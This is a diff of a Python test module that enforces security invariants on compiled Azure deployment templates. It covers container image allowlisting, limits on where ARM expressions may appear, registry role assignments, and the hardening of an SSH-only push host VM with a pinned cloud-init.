+    {"name": "ipconfig", "properties": {"subnet": {"id": "[parameters('subnetId')]"}, "privateIPAllocationMethod": "Dynamic"}}]}
+
+# WI#27 / R-IMAGE-ALLOWLIST (#28): every container image the deployed tree references must be a
+# `<registry>/<path>@sha256:<digest>` that catalogue/images.json lists as a registry entry. The
+# allowlist is parsed and matched by the runtime's own code (poc/sandbox/images.py), so the tree
+# and admission share one notion of "allowlisted". Read from the file every time (never the
+# module's monkeypatchable path).
+IMAGE_ALLOWLIST_FILE = ROOT / "catalogue" / "images.json"
+# Keys that hold a container image reference (ACA containers and init containers), case-folded.
+IMAGE_KEYS = frozenset({"image"})
+# Fix round 1 (S-L1, R5) and fix round 2 (security N1, reviewer N6) scanned ACA resources for
+# image-shaped strings and chased the expressions around them function by function. Round 3's
+# review bypassed that six ways (a `$fxv#` file variable, a module output, a user-defined
+# `__bicep.variables()`, a dotless-i key, `InitContainers` cased differently, a registry-less tag
+# passed by main), after bypasses in rounds 1 and 2. Operator decision 2026-10-21: change the
+# design, not the regexes.
+#
+# Fix round 3: in every resource whose type case-folds to `microsoft.app/`, the contract is an
+# ALLOWLIST BY CONSTRUCTION over the whole compiled resource (every key, `properties` included):
+#   1. Keys: every object key is ASCII, is not an ARM expression, and no object holds two keys
+#      that are equal after case-folding (ARM matches property names case-insensitively).
+#   2. Expressions: every ARM expression string (`[`, not the `[[` escape) sits at a path pinned
+#      in ACA_EXPRESSION_ALLOWLIST, keyed by the case-folded type and the case-folded JSON path
+#      with array items wildcarded (`[*]`). Anything else fails with its path. The allowlist is
+#      exactly what the tree uses today (test_aca_expression_allowlist_is_exactly_what_the_tree_uses)
+#      and holds only scalar leaves, so no container list, container, `template` or `properties`
+#      can ever be an expression (round 1's literal-JSON rule, kept as a pin in that test).
+#   3. Following: an allowed expression may call only parameters(), variables() and json() of a
+#      number (namespaced functions such as `__bicep.variables` are not plain: _ARM_FUNCTION_CALL
+#      reads dotted names). Each variables()/parameters() call must name a literal identifier
+#      (`$fxv#0`, a computed name or any other shape fails closed) and is followed: a variable into
+#      the template (its expressions under the same rules, evaluated by _arm_eval), a parameter
+#      into the value the deployment passes, which is a literal, an expression _arm_eval resolves
+#      in the passing template, or, only where the allowlist entry names a resource type, a module
+#      output (`reference('<module>').outputs.<o>.value`) whose declared value is one resourceId()
+#      call of exactly that type, so it is a resource id string and can carry no object or list.
+#      Anything else fails closed. A followed value carries no expression of its own and passes
+#      rules 1, 4 and 5 like the resource does.
+#   4. Images: every value under a key that case-folds to `image`, after resolution, is a literal
+#      `<registry>/<path>@sha256:<digest>` on catalogue/images.json, whatever its shape
+#      (`alpine:3` fails like a tag does).
+#   5. Kept from rounds 1-2: every literal string shaped like a registry reference, under any
+#      key, and every string naming an `@sha256:` digest, is an image reference too. Registry
+#      hosts match case-insensitively; only an ARM resource type name (capital M, as ARM writes
+#      it) of a provider namespace the tree pins is not image-shaped.
+# The resolved what-if payloads get rules 1, 4 and 5, and no expression at all (an unresolved
+# `reference()` in a Microsoft.App payload fails). Other image-bearing types (Container Instances,
+# sessionPools' customContainerTemplate, deploymentScripts, Web/sites linuxFxVersion) are kept
+# out by the resource inventory; adding one needs an image-path rule here first.
+IMAGE_SHAPED = re.compile(r"(?<![\w./-])(?:[a-z0-9-]+\.)+[a-z]{2,}(?::\d+)?/[a-z0-9._/-]+", re.I)
+_ARM_STRING_LITERAL = re.compile(r"'((?:[^']|'')*)'")
+ACA_EXPRESSION_FUNCTIONS = frozenset({"parameters", "variables", "json"})
+# Dotted names on purpose (fix round 3, M5): a user-defined Bicep function compiles to
+# `__bicep.<name>()`, which must not read as the plain `<name>()`.
+_ARM_FUNCTION_CALL = re.compile(r"([A-Za-z_][\w.]*)\s*\(")
+_ARM_JSON_NUMBER = re.compile(r"json\('-?\d+(?:\.\d+)?'\)", re.I)
+# A followable reference: variables('<identifier>') or parameters('<identifier>'), not preceded by
+# a name character or a dot (so `__bicep.variables(...)` is not one).
+_ARM_NAMED_REFERENCE = re.compile(r"(?<![\w.])(variables|parameters)\('([A-Za-z_]\w*)'\)", re.I)
+_ARM_MODULE_OUTPUT = re.compile(r"\[reference\('([A-Za-z_]\w*)'\)\.outputs\.([A-Za-z_]\w*)\.value\]")
+# `Microsoft.<Provider>/<type>[/<child>...][@<api-version>]`, letters only, with the capital M that
+# ARM and Bicep write. Case-sensitive on purpose: the round-1 (lower-case) pattern could never match
+# a capitalised `Microsoft.`, so the exemption excuses nothing that pattern flagged.
+_ARM_TYPE_NAME = re.compile(r"(Microsoft\.[A-Za-z]+)(?:/[A-Za-z]+)+(?:@\d{4}-\d{2}-\d{2}(?:-preview)?)?")
+ARM_PROVIDER_NAMESPACES = frozenset(t.split("/")[0].lower() for t in EXPECTED_API_VERSIONS)
+# Fix round 3: the only places an ARM expression may sit in a Microsoft.App resource, per type, as
+# {path: None, or the resource type a module output passed there must be a resourceId() of}. WI#13
+# (task jobs, the gateway app) and any new ACA resource add their expression paths here on purpose;
+# an image path admits only an expression that resolves to a literal (rules 3 and 4 above).
+ACA_EXPRESSION_ALLOWLIST = {
+    "Microsoft.App/managedEnvironments": {
+        "name": None,
+        "location": None,
+        "tags": None,
+        "properties.vnetConfiguration.infrastructureSubnetId": "Microsoft.Network/virtualNetworks/subnets",
+        "properties.infrastructureResourceGroup": None,
+    },
+    "Microsoft.App/jobs": {
+        "name": None,
+        "location": None,
+        "tags": None,
+        "properties.environmentId": "Microsoft.App/managedEnvironments",
+        "properties.template.containers[*].image": None,
+        "properties.template.containers[*].resources.cpu": None,
+    },
+}
+# An array item in a path (keys are tuple elements of their own, so no key spelling collides with it).
+_ITEM = None
+
+
+def _aca_path(spec: str) -> tuple:
+    """`a.b[*].c` -> ('a', 'b', _ITEM, 'c'), case-folded."""
+    path: list = []
+    for part in spec.split("."):
+        items = 0
+        while part.endswith("[*]"):
+            part, items = part[:-3], items + 1
+        path += [part.casefold()] + [_ITEM] * items
+    return tuple(path)
+
+
+def _aca_path_text(path: tuple) -> str:
+    """('a', 'b', _ITEM, 'c') -> `a.b[*].c`."""
+    return "".join("[*]" if k is _ITEM else (f".{k}" if i else k) for i, k in enumerate(path))
+
+
+ACA_EXPRESSION_PATHS = {(rtype.casefold(), _aca_path(p)): output for rtype, paths in ACA_EXPRESSION_ALLOWLIST.items()
+                        for p, output in paths.items()}
+
+
+def _aca_expression_path_allowed(rtype: str, path: tuple) -> bool:
+    """The real matcher: exact (case-folded type, case-folded wildcarded path) membership."""
+    return (rtype.casefold(), path) in ACA_EXPRESSION_PATHS
+
+
+def _aca_expression_path_prefix_match(rtype: str, path: tuple) -> bool:
+    """DELIBERATELY WRONG matcher, for the mutation test only (fix round 3): admits any path whose
+    containing object holds an allowlisted path (a prefix match). It shows that the exact matcher
+    is load-bearing: wi27-r3-expression-at-a-non-allowlisted-path slips through this one."""
+    return any(t == rtype.casefold() and p[:len(path) - 1] == path[:-1] for t, p in ACA_EXPRESSION_PATHS)
+
 
 # The workspaces, by the names main passes: the gateway environment's, and (WI#16) two capped
 # ones task code can reach: the bypass evidence (firewall and DNS logs) and the sandbox
@@ -885,38 +1202,46 @@ def _check_resource_inventory(main: dict) -> None:
 
 
 def _check_role_assignments(main: dict) -> None:
-    """Every role assignment in the tree is AcrPull, scoped to the gateway registry (never the
-    anonymous-pull sandbox registry, which carries no role assignment), for exactly the two
-    pull identities, looked up in the PoC resource group."""
+    """Every role assignment in the tree is declared with the registries and is one of: AcrPull,
+    scoped to the gateway registry (never the anonymous-pull sandbox registry), for exactly the two
+    pull identities (one copy loop); or (WI#27) AcrPush, one assignment on each of the two
+    registries, for exactly the push identity. Every identity is looked up in the PoC resource
+    group. Nothing else holds a push-capable role, anywhere."""
     assignments = [t for t in _tree(main) if "roleassignments" in t[0].get("type", "").lower()]
-    assert len(assignments) == 1, f"expected one role assignment declaration, got {len(assignments)}"
-    ra, tpl, deployment = assignments[0]
-    assert ra["type"] == "Microsoft.Authorization/roleAssignments" and not ra.get("existing"), ra["type"]
-    assert deployment is not None, "role assignment declared at subscription scope"
-
-    # Role: AcrPull, by built-in id.
-    assert tpl["variables"]["acrPullRoleId"] == ACR_PULL_ROLE_ID
-    p = ra["properties"]
-    assert p["roleDefinitionId"] == (
-        "[subscriptionResourceId('Microsoft.Authorization/roleDefinitions', variables('acrPullRoleId'))]"
-    ), f"role is not AcrPull: {p['roleDefinitionId']}"
-    assert p["principalType"] == "ServicePrincipal"
-    assert set(p) == {"principalId", "principalType", "roleDefinitionId"}, sorted(p)
-
-    # Scope: the gateway registry declared in the same template, nothing wider or other.
+    assert len(assignments) == 3, f"expected 3 role assignment declarations, got {len(assignments)}"
     registries = _registries(main)
-    assert registries["gateway"][1] is tpl, "role assignment is not declared with the gateway registry"
+    _, tpl, deployment = registries["gateway"]
+    for ra, ra_tpl, ra_dep in assignments:
+        assert ra["type"] == "Microsoft.Authorization/roleAssignments" and not ra.get("existing"), ra["type"]
+        assert ra_dep is not None, "role assignment declared at subscription scope"
+        assert ra_tpl is tpl, "role assignment is not declared with the registries"
+        assert set(ra["properties"]) == {"principalId", "principalType", "roleDefinitionId"}, sorted(ra["properties"])
+        assert ra["properties"]["principalType"] == "ServicePrincipal"
+    assert tpl["variables"]["acrPullRoleId"] == ACR_PULL_ROLE_ID
+    assert tpl["variables"]["acrPushRoleId"] == ACR_PUSH_ROLE_ID
+    role_expr = "[subscriptionResourceId('Microsoft.Authorization/roleDefinitions', variables('{}'))]"
+    pulls = [ra for ra, _, _ in assignments if ra["properties"]["roleDefinitionId"] == role_expr.format("acrPullRoleId")]
+    pushes = [ra for ra, _, _ in assignments if ra["properties"]["roleDefinitionId"] == role_expr.format("acrPushRoleId")]
+    other = [ra["properties"]["roleDefinitionId"] for ra, _, _ in assignments if ra not in pulls and ra not in pushes]
+    assert not other, f"role is not AcrPull or AcrPush: {other}"
+    assert len(pulls) == 1, f"expected one AcrPull declaration (a copy loop), got {len(pulls)}"
+    (ra,) = pulls
+    p = ra["properties"]
+
+    # AcrPull scope: the gateway registry, nothing wider or other.
     assert ra.get("scope") == "[format('Microsoft.ContainerRegistry/registries/{0}', parameters('name'))]", (
         f"role assignment not scoped to the registry: {ra.get('scope')}")
 
-    # Principals: one assignment per entry of pullIdentityNames, each the principal of
+    # AcrPull principals: one assignment per entry of pullIdentityNames, each the principal of
     # the user-assigned identity of that name in this resource group (the lookup carries no
     # scope, resourceGroup or subscriptionId that would point it at a same-named identity elsewhere).
     assert ra.get("copy", {}).get("count") == "[length(parameters('pullIdentityNames'))]", ra.get("copy")
     loop_name = ra["copy"]["name"]
-    lookup = [r for r in _resources(tpl) if r.get("existing")]
-    assert len(lookup) == 1, "expected one identity lookup"
-    (ident,) = lookup
+    lookups = [r for r in _resources(tpl) if r.get("existing")]
+    assert len(lookups) == 2, f"expected two identity lookups (pull loop, push), got {len(lookups)}"
+    loop = [r for r in lookups if "copy" in r]
+    assert len(loop) == 1, f"identity lookup drifted: {[sorted(r) for r in lookups]}"
+    (ident,) = loop
     assert set(ident) == {"copy", "existing", "type", "apiVersion", "name"}, f"identity lookup drifted: {sorted(ident)}"
     assert ident["type"] == "Microsoft.ManagedIdentity/userAssignedIdentities"
     assert ident["name"] == "[parameters('pullIdentityNames')[copyIndex()]]"
@@ -925,12 +1250,31 @@ def _check_role_assignments(main: dict) -> None:
         f"[reference(format('{ident['copy']['name']}[{{0}}]', copyIndex())).principalId]"
     ), f"principal is not the looked-up pull identity: {p['principalId']} ({loop_name})"
 
-    # Resolve pullIdentityNames as main passes it: exactly the two identities that the
-    # identities module creates (count pinned).
+    # Resolve pullIdentityNames as main passes it: exactly the two pull identities.
     passed = deployment["properties"]["parameters"]["pullIdentityNames"]["value"]
     resolved = [_resolve_main_var(main, v) for v in passed]
     assert len(resolved) == len(set(resolved)) == 2, f"AcrPull granted to {resolved}"
-    assert set(resolved) == PULL_IDENTITY_NAMES == _created_identity_names(main), resolved
+    assert set(resolved) == PULL_IDENTITY_NAMES, resolved
+
+    # AcrPush (WI#27): exactly one on each registry, for the push identity alone.
+    (push_ident,) = [r for r in lookups if "copy" not in r]
+    assert push_ident == {"existing": True, "type": "Microsoft.ManagedIdentity/userAssignedIdentities",
+                          "apiVersion": "2023-01-31", "name": "[parameters('pushIdentityName')]"}, (
+        f"identity lookup drifted: {push_ident}")
+    symbols = {id(r): k for k, r in tpl["resources"].items()} if isinstance(tpl["resources"], dict) else {}
+    push_symbol = symbols.get(id(push_ident))
+    scopes = []
+    for push in pushes:
+        assert "copy" not in push, f"AcrPush is a copy loop: {push.get('copy')}"
+        assert push["properties"]["principalId"] == f"[reference('{push_symbol}').principalId]", (
+            f"AcrPush principal is not the push identity lookup: {push['properties']['principalId']}")
+        scopes.append(push.get("scope"))
+    want_scopes = sorted(f"[format('Microsoft.ContainerRegistry/registries/{{0}}', parameters('{REGISTRIES[role][0]}'))]"
+                         for role in REGISTRIES)
+    assert sorted(map(str, scopes)) == want_scopes, f"AcrPush is not on exactly the two registries: {scopes}"
+    push_name = _resolve_main_var(main, deployment["properties"]["parameters"].get("pushIdentityName", {}).get("value", ""))
+    assert push_name == PUSH_IDENTITY_NAME, f"AcrPush granted to {push_name!r}, not the push identity"
+    assert _created_identity_names(main) == IDENTITY_NAMES, f"identities drifted: {_created_identity_names(main)}"
 
 
 def _resolve_main_var(main: dict, expr: str) -> str:
@@ -1010,6 +1354,7 @@ def _nsgs_by_name(main: dict) -> dict[str, tuple[dict, dict, dict | None]]:
 # The compiled expressions each NSG placeholder stands for inside the network module.
 COMPILED_NSG_SUBST = {
     "<infra>": "[parameters('infraSubnetPrefix')]", "<sandbox>": "[parameters('sandboxSubnetPrefix')]",
+    "<build>": "[parameters('buildSubnetPrefix')]",
     "<gateway>": "[parameters('gatewayDestinationPrefix')]",
     "<registry-ip>": "[parameters('registryEndpointIp')]", "<data-ip>": "[parameters('registryDataEndpointIp')]",
     "<sandbox-registry-ip>": "[parameters('sandboxRegistryEndpointIp')]",
@@ -1065,6 +1410,16 @@ def _check_network(main: dict) -> None:
         rt = tables.get(SUBNET_ROUTE_TABLES[subnet])
         want_rt = {"id": f"[resourceId('Microsoft.Network/routeTables', {_expr(rt['name'])})]"} if rt else None
         assert want_rt and sp["routeTable"] == want_rt, f"subnet {subnet} route table drifted: {sp['routeTable']}"
+
+    # The push host's subnet (WI#27): its own prefix, NSG and route table, no delegation, and (fix
+    # round 1, S-L3) no default outbound access, so the VM never gets Azure's implicit public
+    # outbound address; nothing else.
+    sp = by_name[BUILD_SUBNET_NAME]["properties"]
+    rt = tables.get(SUBNET_ROUTE_TABLES[BUILD_SUBNET_NAME])
+    want = {"addressPrefix": f"[parameters('{SUBNET_PREFIX_PARAMS[BUILD_SUBNET_NAME]}')]", "defaultOutboundAccess": False,
+            "networkSecurityGroup": nsg_ref[BUILD_NSG],
+            "routeTable": {"id": f"[resourceId('Microsoft.Network/routeTables', {_expr(rt['name'])})]"} if rt else None}
+    assert sp == want, f"subnet {BUILD_SUBNET_NAME} drifted: {sp}"
 
     # Azure Firewall's subnets: exactly their prefix (no NSG, no route table, no delegation).
     for subnet in FIREWALL_SUBNETS:
@@ -1413,11 +1768,26 @@ def _check_one_workspace(name: str, law: dict, law_tpl: dict, logs: dict) -> Non
 
 
 def _check_identities(main: dict) -> None:
-    """The only identities are the two user-assigned managed identities, declared together in
-    one module that declares nothing else (no federated credential), carrying no properties;
-    no resource carries an `identity` block (system-assigned or attached)."""
+    """The only identities are the three user-assigned managed identities, declared together in
+    one module that declares nothing else (no federated credential), carrying no properties.
+    No resource carries an `identity` block (system-assigned or attached) except (WI#27) the push
+    host VM, which carries exactly the push identity; and no ACA resource (environment, app, job)
+    references a user-assigned identity anywhere (a registry `identity`, an identity block), so
+    the push identity is attachable in neither ACA environment."""
+    for r, _, deployment in _tree(main):
+        if "identity" not in r:
+            continue
+        assert r["type"] == "Microsoft.Compute/virtualMachines", (
+            f"resource carries a managed identity block: {r.get('name')}: {r['identity']}")
+        assert r["identity"] == EXPECTED_PUSH_HOST_IDENTITY, f"push host identity drifted: {r['identity']}"
+        passed = (deployment or {}).get("properties", {}).get("parameters", {}).get("identityName", {}).get("value", "")
+        name = _resolve_main_var(main, passed)
+        assert name == PUSH_IDENTITY_NAME, f"push host carries identity {name!r}, not the push identity"
     for r, _, _ in _tree(main):
-        assert "identity" not in r, f"resource carries a managed identity block: {r.get('name')}: {r['identity']}"
+        if r.get("type", "").lower().startswith("microsoft.app/"):
+            blob = json.dumps(r).lower()
+            assert "userassignedidentities" not in blob and "microsoft.managedidentity" not in blob, (
+                f"ACA resource references a managed identity: {r.get('name')}")
     created = [(r, tpl) for r, tpl, _ in _tree(main)
                if r["type"] == "Microsoft.ManagedIdentity/userAssignedIdentities" and not r.get("existing")]
     assert len({id(t) for _, t in created}) == 1, "identities declared in more than one module"
@@ -1425,7 +1795,7 @@ def _check_identities(main: dict) -> None:
     assert not others, f"identities module declares more than identities: {others}"
     for r, _ in created:
         assert set(r) == {"type", "apiVersion", "name", "location", "tags"}, f"identity drifted: {r['name']}: {sorted(r)}"
-    assert _created_identity_names(main) == PULL_IDENTITY_NAMES, f"identities drifted: {_created_identity_names(main)}"
+    assert _created_identity_names(main) == IDENTITY_NAMES, f"identities drifted: {_created_identity_names(main)}"
 
 
 def _json_keys(node):
@@ -1438,16 +1808,49 @@ def _json_keys(node):
             yield from _json_keys(value)
 
 
-def _credential_scan_view(resource: dict) -> dict:
+# WI#27: the push host's SSH public key, the one key-shaped value in the tree, by its exact
+# names: main's parameter (no default), the push host module's parameter, and main passing one to
+# the other. Its type must be a plain string (a secure type is flagged separately). Fix round 3
+# (R-F6): each name is exempt in its own template only, {parameter: "main" or "push host"}: main's
+# pushHostSshPublicKey, and sshPublicKey in the push host module (the template declaring the VM)
+# and on that module's deployment. The same names anywhere else are credential-shaped.
+SSH_KEY_PARAMS = {"pushHostSshPublicKey": "main", "sshPublicKey": "push host"}
+
+
+def _push_host_templates(main: dict) -> list[dict]:
+    """The templates declaring a VM (the push host module; _check_push_host pins exactly one)."""
+    return [tpl for r, tpl, _ in _tree(main)
+            if r.get("type") == "Microsoft.Compute/virtualMachines" and not r.get("existing")]
+
+
+def _credential_scan_view(resource: dict, push_host_templates: list[dict] | tuple = ()) -> dict:
     """The resource as the credential scan sees it. A module deployment is seen without its inline
-    template (_walk_templates scans that template on its own). The one exception: a storage
+    template (_walk_templates scans that template on its own). The exceptions: a storage
     account's `allowSharedKeyAccess` (credential-shaped by name) when it is exactly False, i.e.
-    shared-key access OFF (WI#16 flow-log storage). Set to anything else, it is flagged."""
+    shared-key access OFF (WI#16 flow-log storage); and (WI#27) the push host VM's
+    `disablePasswordAuthentication` when exactly True and its `ssh.publicKeys` when exactly the
+    one pinned entry (a public key from the module parameter); the push host module deployment's
+    `sshPublicKey` parameter when it is exactly main's pushHostSshPublicKey (fix round 3, R-F6: on
+    that deployment only, the one whose template is in `push_host_templates`). Anything else is
+    flagged."""
     if _nested(resource) is not None:
         scanned = copy.deepcopy(resource)
         del scanned["properties"]["template"]
+        params = scanned["properties"].get("parameters") or {}
+        if (any(_nested(resource) is t for t in push_host_templates)
+                and params.get("sshPublicKey") == {"value": "[parameters('pushHostSshPublicKey')]"}):
+            del params["sshPublicKey"]
         return scanned
     props = resource.get("properties") or {}
+    if resource.get("type") == "Microsoft.Compute/virtualMachines":
+        linux = ((props.get("osProfile") or {}).get("linuxConfiguration") or {})
+        scanned = copy.deepcopy(resource)
+        slinux = scanned["properties"]["osProfile"]["linuxConfiguration"] if linux else {}
+        if linux.get("disablePasswordAuthentication") is True:
+            del slinux["disablePasswordAuthentication"]
+        if linux.get("ssh") == {"publicKeys": PUSH_HOST_SSH_KEYS}:
+            del slinux["ssh"]
+        return scanned
     if resource.get("type") != "Microsoft.Storage/storageAccounts" or props.get("allowSharedKeyAccess") is not False:
         return resource
     scanned = copy.deepcopy(resource)
@@ -1467,7 +1870,9 @@ def _check_credentials(main: dict) -> None:
     assert outputs == EXPECTED_MAIN_OUTPUTS, (
         f"main outputs drifted: added {sorted(outputs - EXPECTED_MAIN_OUTPUTS)}, "
         f"removed {sorted(EXPECTED_MAIN_OUTPUTS - outputs)}")
+    push_host_templates = _push_host_templates(main)
     for t in _walk_templates(main):
+        where = "main" if t is main else "push host" if any(t is p for p in push_host_templates) else None
         for section in ("parameters", "outputs"):
             for name, decl in t.get(section, {}).items():
                 assert decl.get("type", "").lower() not in ("securestring", "secureobject"), (
@@ -1476,10 +1881,15 @@ def _check_credentials(main: dict) -> None:
         for name in t.get("outputs", {}):
             assert not SECRET_NAME.search(name), f"output {name!r} looks like a credential"
         for r in _resources(t):
-            for key in _json_keys(_credential_scan_view(r)):
+            for key in _json_keys(_credential_scan_view(r, push_host_templates)):
                 assert not CREDENTIAL_KEY.search(key), f"credential-shaped property: {key} on {r.get('name')}"
         for section in ("parameters", "variables", "outputs"):
-            for key in _json_keys(t.get(section, {})):
+            entries = t.get(section, {})
+            if section == "parameters":
+                entries = {k: v for k, v in entries.items()
+                           if not (where is not None and SSH_KEY_PARAMS.get(k) == where
+                                   and v == {"type": "string", **({"metadata": v["metadata"]} if "metadata" in v else {})})}
+            for key in _json_keys(entries):
                 assert not CREDENTIAL_KEY.search(key), f"credential-shaped {section[:-1]}: {key}"
 
 
@@ -1818,7 +2228,8 @@ def _check_firewall(main: dict) -> None:
         f"firewall policy drifted: {p['firewallPolicy']}")
     assert _passed_literal(deployment, policy["name"]) == FIREWALL_POLICY, f"firewall policy name drifted: {policy['name']}"
     assert policy["properties"] == EXPECTED_FIREWALL_POLICY_PROPERTIES, f"firewall policy drifted: {policy['properties']}"
-    params = {"infraSubnetPrefix": "<infra>", "sandboxSubnetPrefix": "<sandbox>", "policyName": FIREWALL_POLICY}
+    params = {"infraSubnetPrefix": "<infra>", "sandboxSubnetPrefix": "<sandbox>", "buildSubnetPrefix": "<build>",
+              "policyName": FIREWALL_POLICY}
     variables = {**tpl.get("variables", {}), "entraLoginHost": ENTRA_LOGIN_HOST}
     assert tpl.get("variables", {}).get("entraLoginHost") == ENTRA_LOGIN_HOST_EXPR, (
         f"Entra login host drifted: {tpl.get('variables', {}).get('entraLoginHost')}")
@@ -1833,14 +2244,17 @@ def _check_firewall(main: dict) -> None:
     assert set(rules) == set(EXPECTED_FIREWALL_RULES), f"firewall rule collection groups drifted: {sorted(rules)}"
     for gname, want in EXPECTED_FIREWALL_RULES.items():
         assert rules[gname] == want, f"firewall rules drifted: {gname}: {rules[gname]}"
-    # Order: the deny-all group after the platform group, the firewall after both.
-    assert symbols.get(id(groups["rcg-platform"])) in groups["rcg-deny-all"].get("dependsOn", []), (
-        "deny-all rule collection group is not ordered after the platform group")
+    # Order: the build group after the platform group, the deny-all group after both, the firewall
+    # after all three (one rule collection group at a time).
+    assert symbols.get(id(groups["rcg-platform"])) in groups["rcg-build"].get("dependsOn", []), (
+        "build rule collection group is not ordered after the platform group")
+    assert {symbols.get(id(groups[g])) for g in ("rcg-platform", "rcg-build")} <= set(
+        groups["rcg-deny-all"].get("dependsOn", [])), "deny-all rule collection group is not ordered after the others"
     assert {symbols.get(id(g)) for g in groups.values()} <= set(fw.get("dependsOn", [])), (
         f"firewall is not ordered after its rule collection groups: {fw.get('dependsOn')}")
 
     # Sources and next hop: main's prefixes and its one firewall IP, unchanged.
-    for name in ("infraSubnetPrefix", "sandboxSubnetPrefix"):
+    for name in ("infraSubnetPrefix", "sandboxSubnetPrefix", "buildSubnetPrefix"):
         assert passed.get(name) == f"[parameters('{name}')]", f"firewall {name} is not main's parameter: {passed.get(name)}"
     assert passed.get("expectedPrivateIp") == "[variables('firewallPrivateIp')]", (
         f"firewall expectedPrivateIp is not main's: {passed.get('expectedPrivateIp')}")
@@ -2051,6 +2465,416 @@ def _check_probe_job(main: dict) -> None:
     assert gw_symbol in deployment.get("dependsOn", []), f"probe job is not ordered after the gateway DNS module"
 
 
+# ---- WI#27: the push host and the image allowlist
+
+
+def _check_cloud_init(custom_data: str) -> None:
+    """The push host's customData (fix round 1, S-M1): base64 of exactly the pinned cloud-init."""
+    try:
+        text = base64.b64decode(custom_data, validate=True).decode()
+    except (ValueError, UnicodeDecodeError):
+        raise AssertionError(f"push host customData is not base64 text: {custom_data[:40]!r}") from None
+    assert text.startswith(PUSH_HOST_CLOUD_INIT_HEADER), f"push host cloud-init has no cloud-config header: {text[:40]!r}"
+    for line in PUSH_HOST_CLOUD_INIT_REQUIRED:
+        assert line in text, f"push host cloud-init drifted: missing {line!r}"
+    for bad in PUSH_HOST_CLOUD_INIT_FORBIDDEN:
+        assert bad not in text, f"push host cloud-init drifted: contains {bad!r}"
+    pos = 0
+    for line in PUSH_HOST_CLOUD_INIT_RUNCMD_ORDER:
+        found = text.find(line, pos)
+        assert found >= 0, f"push host cloud-init runcmd drifted: {line.strip()!r} missing or out of order"
+        pos = found + len(line)
+    m = CREDENTIAL_VALUE.search(text)
+    assert not m, f"push host cloud-init carries a credential-shaped value: {m.group(0) if m else ''}"
+    digest = hashlib.sha256(text.encode()).hexdigest()
+    assert digest == PUSH_HOST_CLOUD_INIT_SHA256, (
+        f"push host cloud-init bytes drifted: sha256 {digest} != {PUSH_HOST_CLOUD_INIT_SHA256} (re-pin in review)")
+
+
+def _check_push_host(main: dict) -> None:
+    """The push host: one VM, alone with its one NIC in its module (plus the push identity lookup).
+    The NIC has exactly one private IP configuration in snet-build (wired by name) and no public
+    IP; the VM has exactly the pinned properties: password login off, the SSH public key from
+    main's default-less parameter, Trusted Launch with Secure Boot and vTPM, encryption at host,
+    the OS image pinned by version, that NIC, and (fix round 1, S-M1) the pinned first-boot
+    cloud-init as customData. Created after both egress layers (firewall, DNS policy), the
+    identities module and (R10) the flow log."""
+    vms = _tree_all(main, "Microsoft.Compute/virtualMachines")
+    assert len(vms) == 1, f"expected one VM in the tree (the push host), got {len(vms)}"
+    vm, tpl, deployment = vms[0]
+    assert deployment is not None and _passed_literal(deployment, vm["name"]) == PUSH_HOST_VM, (
+        f"push host name drifted: {vm['name']}")
+    passed = {k: v.get("value") for k, v in deployment["properties"]["parameters"].items()}
+
+    # The NIC: no public IP, checked ahead of the exact shape.
+    nics = _tree_all(main, "Microsoft.Network/networkInterfaces")
+    for nic, _, _ in nics:
+        for ipc in (nic.get("properties") or {}).get("ipConfigurations") or []:
+            assert "publicIPAddress" not in (ipc.get("properties") or {}), (
+                f"push host NIC carries a public IP: {ipc['properties']['publicIPAddress']}")
+    assert len(nics) == 1 and nics[0][1] is tpl, f"NICs drifted: {[(n['name'], t is tpl) for n, t, _ in nics]}"
+    nic = nics[0][0]
+    assert nic["name"] == "[format('nic-{0}', parameters('name'))]", f"push host NIC name drifted: {nic['name']}"
+    assert set(nic) <= {"type", "apiVersion", "name", "location", "tags", "properties"}, f"push host NIC drifted: {sorted(nic)}"
+    assert nic["properties"] == EXPECTED_PUSH_HOST_NIC_PROPERTIES, f"push host NIC drifted: {nic['properties']}"
+    _check_subnet_wiring(main, passed.get("subnetId", ""), BUILD_SUBNET_NAME, "push host")
+
+    # The VM: the load-bearing pins first (clear messages), then the exact property set.
+    p = vm.get("properties") or {}
+    os_profile = p.get("osProfile") or {}
+    linux = os_profile.get("linuxConfiguration") or {}
+    assert linux.get("disablePasswordAuthentication") is True and "adminPassword" not in os_profile, (
+        f"push host allows password login: {linux.get('disablePasswordAuthentication')!r}")
+    version = ((p.get("storageProfile") or {}).get("imageReference") or {}).get("version")
+    assert isinstance(version, str) and PINNED_IMAGE_VERSION.fullmatch(version), (
+        f"push host OS image is not pinned by version: {version!r}")
+    assert p.get("securityProfile") == PUSH_HOST_SECURITY, f"push host security profile drifted: {p.get('securityProfile')}"
+    custom_data = os_profile.get("customData")
+    assert custom_data, "push host has no cloud-init customData"
+    try:
+        resolved = _arm_eval(custom_data, tpl.get("variables", {}), {})
+    except AssertionError:
+        raise AssertionError(f"push host customData is not a resolvable literal: {custom_data}") from None
+    assert isinstance(resolved, str), f"push host customData is not a string: {resolved!r}"
+    _check_cloud_init(resolved)
+    p = copy.deepcopy(p)
+    p["osProfile"]["customData"] = PUSH_HOST_CLOUD_INIT
+    assert p == EXPECTED_PUSH_HOST_VM_PROPERTIES, f"push host VM drifted: {p}"
+    assert set(vm) <= {"type", "apiVersion", "name", "location", "tags", "identity", "properties", "dependsOn"}, (
+        f"push host VM drifted: {sorted(vm)}")
+    assert vm.get("identity") == EXPECTED_PUSH_HOST_IDENTITY, f"push host identity drifted: {vm.get('identity')}"
+    assert _resolve_main_var(main, passed.get("identityName", "")) == PUSH_IDENTITY_NAME, (
+        f"push host identity is not the push identity: {passed.get('identityName')}")
+    lookups = [r for r in _resources(tpl) if r.get("existing")]
+    assert lookups == [{"existing": True, "type": "Microsoft.ManagedIdentity/userAssignedIdentities",
+                        "apiVersion": "2023-01-31", "name": "[parameters('identityName')]"}], (
+        f"push host identity lookup drifted: {lookups}")
+    assert passed.get("adminUsername") == PUSH_HOST_ADMIN, f"push host admin user drifted: {passed.get('adminUsername')}"
+    # The SSH public key: main's parameter, unchanged, without a default (no key material in the tree).
+    assert passed.get("sshPublicKey") == "[parameters('pushHostSshPublicKey')]", (
+        f"push host SSH key is not main's parameter: {passed.get('sshPublicKey')}")
+    decl = main.get("parameters", {}).get("pushHostSshPublicKey", {})
+    assert decl.get("type") == "string" and "defaultValue" not in decl, f"push host SSH key parameter drifted: {decl}"
+    types = sorted(r["type"] for r in _resources(tpl) if not r.get("existing"))
+    assert types == ["Microsoft.Compute/virtualMachines", "Microsoft.Network/networkInterfaces"], (
+        f"push host module drifted: {types}")
+
+    # Ordering in main: after both egress layers, the identities module and (fix round 1, R10)
